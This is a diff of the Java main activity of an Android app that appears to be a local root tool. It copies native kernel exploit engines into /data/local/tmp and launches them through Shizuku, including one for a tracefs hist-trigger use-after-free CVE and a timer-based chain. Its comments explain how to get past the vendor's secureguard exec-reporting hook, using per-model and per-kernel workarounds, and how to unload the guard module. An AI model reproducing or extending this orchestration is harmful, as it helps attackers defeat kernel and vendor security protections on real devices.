+                        + "cat /proc/sys/kernel/panic_on_warn 2>&1"}, baseEnv, "/")
+                        .replace("\r", "").replace("__EXIT__0", "").trim();
+                append("[*] 清 panic_on_warn: " + w);
+                if (!w.endsWith("0"))
+                    append("[!] panic_on_warn 清不掉（shell 无权）——99491 链一 WARN 就会重启");
+            }
+        } catch (Throwable t) {
+            append("[!] 读 panic_on_warn 失败: " + t);
+        }
         String launch = "";
         String bg = "setsid sh " + work + "/run.sh </dev/null > " + logPath
                 + " 2>&1 & sleep 1; echo UHIDROOT_STARTED";
@@ -2939,6 +4195,9 @@ public class MainActivity extends Activity {
                     "tail -n 200 " + logPath + " 2>/dev/null"}, baseEnv, "/");
             if (!tail.contains("__ERR__") && !tail.trim().isEmpty())
                 last = tail;
+            /* 99491 一 WARN 就 panic：重启后 /data/local/tmp 还在但 Shizuku 没了，
+             * 所以每轮都把这份 log 存进 App 私有目录，重启后还能导出。 */
+            snapshotOneLog(logPath, baseEnv);
             if (tail.contains("TOOL_RC="))
                 break;
         }
@@ -3657,6 +4916,81 @@ public class MainActivity extends Activity {
      * CAP_SYS_MODULE（uid 仍 2000）→ child 自己 rmmod oplus_secure_guard →
      * 最后零写 uid/gid → child setresgid/setuid(0) 并 exec 一次性验证 shell
      * （id + attr/current + echo ROOT_SHELL_OK）。成功标志是 ROOT_SHELL_OK。 */
+    /* CVE-2026-97935 · tracefs 命名 hist 触发器 UAF（juzi-spin）。
+     * 引擎放 /data/local/tmp/juzi-spin，profile 由 assets 写 /data/local/tmp/juzi.profile；
+     * 6.1 这条路在 creds 阶段之后走 ksud late-load（EK_KSKUD/EK_KMI/EK_PKG），
+     * 不装 kernelsu .ko。输出重定向到 /data/local/tmp/juzi-stage.log。 */
+    private String runJuzi97935(String[] baseEnv, Option opt) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        String work = "/data/local/tmp";
+        String logPath = "/data/local/tmp/juzi-stage.log";
+        /* 上一轮的 juzi-spin 在 verify 之后 for(;;) pause() 常驻，直接 cp 到同名文件
+         * 会 "Text file busy"。先杀掉残留、再拷到临时文件 mv 过去。
+         * 注意用 pidof（按进程名精确匹配 juzi-spin），不能用 ps|grep：那条 sh 命令行
+         * 自己就带 "juzi-spin" 字样，grep 会匹配到自己，kill -9 把自己干掉（beta15
+         * 日志里 "juzi-spin 已部署: 137" 就是这么来的，cp 根本没执行）。 */
+        String co = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                "for p in $(pidof juzi-spin 2>/dev/null); do kill -9 $p 2>/dev/null; done; "
+                        + "sleep 0.2; "
+                        + "rm -f " + work + "/juzi-spin.new; "
+                        + "cp '" + nativeDir + "/libjuzi97935.so' " + work + "/juzi-spin.new"
+                        + " && chmod 755 " + work + "/juzi-spin.new"
+                        + " && mv -f " + work + "/juzi-spin.new " + work + "/juzi-spin"
+                        + " && wc -c " + work + "/juzi-spin"},
+                baseEnv, "/");
+        append("[*] juzi-spin 已部署: " + co.replace("__EXIT__", "").trim());
+        File dir = new File(getExternalFilesDir(null), "juzi");
+        if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
+        File pf = copyAsset(opt.arg, new File(dir, "juzi.profile"));
+        String pfOut = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                "cp '" + pf.getAbsolutePath() + "' " + work + "/juzi.profile"
+                        + " && chmod 644 " + work + "/juzi.profile && wc -c " + work + "/juzi.profile"},
+                baseEnv, "/");
+        append("[*] 97935 profile 已部署: " + pfOut.replace("__EXIT__", "").trim());
+        String ksud = "";
+        try {
+            ksud = getPackageManager().getApplicationInfo(managerPkg, 0).nativeLibraryDir
+                    + "/libksud.so";
+        } catch (Throwable ignored) {}
+        if (!ksud.isEmpty()) {
+            Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cp '" + ksud + "' /data/local/tmp/ksud && chmod 755 /data/local/tmp/ksud"},
+                    baseEnv, "/");
+        }
+        String cmd = "rm -f " + logPath + "; cd " + work
+                + " && EK_SCHEME=cve-2026-97935 EK_PROFILE=" + work + "/juzi.profile"
+                + " EK_KMI=android14-6.1 EK_PKG=" + managerPkg
+                + " EK_KSKUD=/data/local/tmp/ksud EK_UID0=1"
+                + " setsid ./juzi-spin run </dev/null > " + logPath
+                + " 2>&1 & sleep 1; echo JUZI_STARTED";
+        String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
+        StringBuilder sb = new StringBuilder(out);
+        for (int i = 0; i < 150; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 200 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            boolean done = tail.contains("ksu: done uid=")
+                    || tail.contains("97935: prep failed")
+                    || tail.contains("LEAK_FAIL")
+                    || tail.contains("B_REG_FAIL")
+                    || tail.contains("97935: ") && tail.contains("failed")
+                    || tail.contains("BINDING INCOMPLETE")
+                    || tail.contains("PROFILE RELEASE MISMATCH")
+                    || tail.contains("ksu: load FAILED")
+                    || tail.contains("ksu: guard unload FAILED")
+                    || tail.contains("module unresolved 15s");
+            if (done) {
+                sb.append(tail);
+                return sb.toString();
+            }
+            if (i > 0 && i % 15 == 0) {
+                append("[*] 97935 仍在执行，已等待 " + (i * 2) + " 秒…");
+            }
+            if (i == 149) sb.append(tail);
+        }
+        return sb.toString();
+    }
+
     private String runTimerCapfirst(String[] baseEnv, Option opt) throws Exception {
         String nativeDir = getApplicationInfo().nativeLibraryDir;
         String logPath = "/data/local/tmp/timer98260.log";
@@ -3724,9 +5058,12 @@ public class MainActivity extends Activity {
         } catch (Throwable t) {
             append("[!] 管理器 ksud 探测失败: " + t);
         }
+        String kpEnv = kpTimerEnv(baseEnv);
         String cmd = "rm -f " + logPath + "; cd " + work
-                + " && MGR_PKG=" + managerPkg + ksuEnv
-                + " setsid /system/bin/sh " + work + "/oplus98260_stage.sh </dev/null > " + logPath
+                + " && MGR_PKG=" + managerPkg + ksuEnv + kpEnv
+                + " setsid /system/bin/sh -c '/system/bin/sh " + work + "/oplus98260_stage.sh;"
+                + " echo ENGINE_RC=$?'"
+                + " </dev/null > " + logPath
                 + " 2>&1 & sleep 1; echo TIMER_STARTED";
         String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
         StringBuilder sb = new StringBuilder(out);
@@ -3749,7 +5086,9 @@ public class MainActivity extends Activity {
                     || tail.contains("no CAP_SYS_MODULE-capable plant value")
                     || tail.contains("guard still present after CAP_SYS_MODULE plant")
                     || tail.contains("no successful uid plant")
-                    || tail.contains("not supported");
+                    || tail.contains("not supported")
+                    || tail.contains("ENGINE_RC=")
+                    || tail.contains("[sig] ");
             if (done) {
                 sb.append(tail);
                 return sb.toString();
@@ -3796,23 +5135,56 @@ public class MainActivity extends Activity {
          * 检测到这种钩子（且 BL 未解锁）时改到 /data/local/tmp 跑：钩子对该前缀只做
          * root_check 不上报；ksud 也指到 /data/local/tmp/ksud（上面已从管理器拷好）。 */
         boolean sgHook = hasSecureguardExecHook(baseEnv);
+        /* g5fd39602326e（6.12.69，OnePlus 15 / Turbo 7 Pro 系，含 Ace 6 至尊版
+         * PMB110 17.0.1.200）：这台实测带 execveat 上报钩子，但
+         * hasSecureguardExecHook() 的三个探测点在上面全读不到（/proc/kallsyms 对
+         * shell 不可读 → preflight 的 kallsyms=no；tracefs 没有 secureguard 事件名；
+         * 模块名是 oplus_secure_guard_new 不是老名）→ 判成“钩子=false”，引擎就在
+         * /data/app nativeLibraryDir 里跑，run_plant 的 execve("/proc/self/exe")
+         * 命中上报 → 弹“安全警告”+15 秒重启（日志里 98260 还没拿到 root 就弹了）。
+         * 这一支固定按 6.1 的做法：一律拷到 /data/local/tmp 跑，并带
+         * MGR_KSUD=/data/local/tmp/ksud（root 后 exec /data/app/.../libksud.so 会被
+         * execve_block，管理器那份上面已经拷成 /data/local/tmp/ksud）。
+         * 同一机型（一加 Ace6 至尊版 / OnePlus Ace6 Ultra = PMB110 / OP64D7L1）的
+         * 其它版本一起覆盖：17.0.2.300 → 6.12.69 gb1d12d482d76（同 gb1d 日志里
+         * 检测同样是“钩子=false”）、16.0.10.500 → 6.12.58 g7704a1ae279b，
+         * 以及 Shark-en 表里列到的 6.12.69 g242e1a07f878。按机型判断就不会波及
+         * 共用这几支内核的其他机型（OnePlus 15 / Ace7 等）。 */
+        /* 所有 6.12 内核也固定走 /data/local/tmp（和 6.1 两段式一样）：
+         * MTK secureguard 的 execveat 上报钩子在这几支 6.12 上探测不到
+         * （/proc/kallsyms 不可读、tracefs 没事件名、模块名是
+         * oplus_secure_guard_new），sgHook 恒为 false → 引擎在 /data/app
+         * nativeLibraryDir 里 execve("/proc/self/exe") 命中上报 →
+         * 弹“安全警告”+15 秒重启。钩子对 /data/local/tmp 前缀只做
+         * root_check 不上报。 */
+        boolean forceTmp = release.contains("g5fd39602326e")
+                || Build.MODEL.contains("PMB110")
+                || Build.MODEL.contains("OP64D7L1")
+                || release.startsWith("6.12")
+                /* PYS110：GhostKey 也是把 native 拷到 /data/local/tmp 再跑；
+                 * MTK 的 execveat/secureguard 钩子只对 /data/local/tmp 豁免，而
+                 * 我们的 plant 正是靠 execve("/proc/self/exe") 触发的。 */
+                || release.contains("g9f3e0d04f8d6");
         String runDir = nativeDir;
         String runTlib = tlib;
         String sgEnv = "";
-        if (sgHook) {
+        if (sgHook || forceTmp) {
             String dst = "/data/local/tmp/" + tlib;
             String cpOut = Shz.exec(new String[]{"/system/bin/sh", "-c",
                     "cp '" + nativeDir + "/" + tlib + "' " + dst
                             + " && chmod 755 " + dst + " && ls -l " + dst},
                     baseEnv, "/");
-            append("[*] 检测到 secureguard exec 钩子 → Timer 改到 /data/local/tmp 运行: "
+            append((sgHook ? "[*] 检测到 secureguard exec 钩子 → Timer 改到 /data/local/tmp 运行: "
+                    : "[*] 固定走 /data/local/tmp（execveat 钩子检测不命中）: ")
                     + cpOut.replace("__EXIT__", "").trim());
             runDir = "/data/local/tmp";
             sgEnv = " MGR_KSUD=/data/local/tmp/ksud";
         }
+        String kpEnv = kpTimerEnv(baseEnv);
         String cmd = "rm -f " + logPath + "; cd " + runDir
-                + " && MGR_PKG=" + managerPkg + sgEnv
-                + " setsid ./" + runTlib + " fake </dev/null > " + logPath
+                + " && MGR_PKG=" + managerPkg + sgEnv + kpEnv
+                + " setsid /system/bin/sh -c './" + runTlib + " fake; echo ENGINE_RC=$?'"
+                + " </dev/null > " + logPath
                 + " 2>&1 & sleep 1; echo TIMER_STARTED";
         String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
         StringBuilder sb = new StringBuilder(out);
@@ -3842,7 +5214,9 @@ public class MainActivity extends Activity {
                     || tail.contains("timer site slide not page aligned")
                     || tail.contains("victim not captured")
                     || tail.contains("bad base=")
-                    || tail.contains("not supported");
+                    || tail.contains("not supported")
+                    || tail.contains("ENGINE_RC=")
+                    || tail.contains("[sig] ");
             if (done) {
                 sb.append(tail);
                 return sb.toString();
@@ -4762,6 +6136,23 @@ public class MainActivity extends Activity {
         }
     }
 
+    /** 只快照一份日志（给会 panic 的链用：每 2 秒存一次，重启后可导出）。 */
+    private void snapshotOneLog(String path, String[] env) {
+        try {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cat " + path + " 2>/dev/null"}, env, "/");
+            if (out == null || out.contains("__ERR__")) return;
+            out = out.replace("__EXIT__0", "");
+            if (out.trim().isEmpty()) return;
+            File dir = new File(getFilesDir(), "tmp-logs");
+            if (!dir.exists() && !dir.mkdirs()) return;
+            File dst = new File(dir, snapshotName(path));
+            FileOutputStream fos = new FileOutputStream(dst);
+            fos.write(out.getBytes("UTF-8"));
+            fos.close();
+        } catch (Throwable ignored) {}
+    }
+
     /**
      * 把 /data/local/tmp 下的运行日志复制到 App 私有目录。Shizuku / 无线 ADB
      * 一旦可用就调用：重启或断开后 /data/local/tmp 就读不到了，有了快照，
@@ -4993,7 +6384,7 @@ public class MainActivity extends Activity {
 
     private void startRun() {
         if (running) return;
-        if (match == null || options.isEmpty()) {
+        if (options.isEmpty()) {
             setStatus(CHIP_RED, "内核未匹配");
             append("[-] 当前内核不在支持列表中: " + release);
             return;
@@ -5046,6 +6437,14 @@ public class MainActivity extends Activity {
             } else {
                 append("[-] 未授权 VPN，98432 测试未启动");
                 finishCve98432Test(false);
+            }
+        } else if (requestCode == REQ_KP_IMG || requestCode == REQ_KP_JSON) {
+            if (resultCode == RESULT_OK && data != null && data.getData() != null) {
+                final Uri u = data.getData();
+                final boolean isImg = requestCode == REQ_KP_IMG;
+                new Thread(new Runnable() {
+                    @Override public void run() { doKernelProfileImport(u, isImg); }
+                }, "kp-import").start();
             }
         }
     }
@@ -5255,11 +6654,13 @@ public class MainActivity extends Activity {
                     String nativeDir = getApplicationInfo().nativeLibraryDir;
                     String filesDir = getFilesDir().getAbsolutePath();
                     final boolean allowShellOn = prefs.getBoolean("allow_shell", true);
-                    String[] baseEnv = {
-                            "PATH=/system/bin:/system/xbin:/data/adb/ksu/bin",
-                            "HOME=/",
-                            "ALLOW_SHELL=" + (allowShellOn ? "--allow-shell" : "")
-                    };
+                    java.util.ArrayList<String> beList = new java.util.ArrayList<String>();
+                    beList.add("PATH=/system/bin:/system/xbin:/data/adb/ksu/bin");
+                    beList.add("HOME=/");
+                    beList.add("ALLOW_SHELL=" + (allowShellOn ? "--allow-shell" : ""));
+                    if (release.contains("g9f3e0d04f8d6"))
+                        beList.add("CVE98260_WD=1");   /* PYS110: 加独立看门狗进程 */
+                    String[] baseEnv = beList.toArray(new String[0]);
                     append("[*] allow_shell: "
                             + (allowShellOn ? "开（提权后 shell 自动获得 root）" : "关"));
                     boolean installed = false;
@@ -5311,6 +6712,12 @@ public class MainActivity extends Activity {
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 Timer capfirst 引擎，最长等待 300 秒…");
                         chainOut = runTimerCapfirst(baseEnv, opt);
+                        append(chainOut);
+                    } else if ("juzi".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 97935 引擎，最长等待 300 秒…");
+                        chainOut = runJuzi97935(baseEnv, opt);
                         append(chainOut);
                     } else if ("cve99235".equals(opt.kind)) {
                         append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
@@ -5705,6 +7112,20 @@ public class MainActivity extends Activity {
                 pth.lineTo(cx - r * 0.80f, cy - r * 0.56f);
                 pth.close();
                 c.drawPath(pth, p);
+            } else if (kind == 2) {
+                /* 设置：齿轮（内圆 + 8 个齿） */
+                p.setStyle(Paint.Style.STROKE);
+                p.setStrokeWidth(Math.max(1.5f, r * 0.16f));
+                c.drawCircle(cx, cy, r * 0.42f, p);
+                p.setStrokeCap(Paint.Cap.ROUND);
+                for (int i = 0; i < 8; i++) {
+                    double a = Math.PI / 4.0 * i;
+                    float x1 = cx + (float) Math.cos(a) * r * 0.62f;
+                    float y1 = cy + (float) Math.sin(a) * r * 0.62f;
+                    float x2 = cx + (float) Math.cos(a) * r * 0.96f;
+                    float y2 = cy + (float) Math.sin(a) * r * 0.96f;
+                    c.drawLine(x1, y1, x2, y2, p);
+                }
             } else {
                 p.setStyle(Paint.Style.STROKE);
                 p.setStrokeWidth(Math.max(1.6f, r * 0.17f));
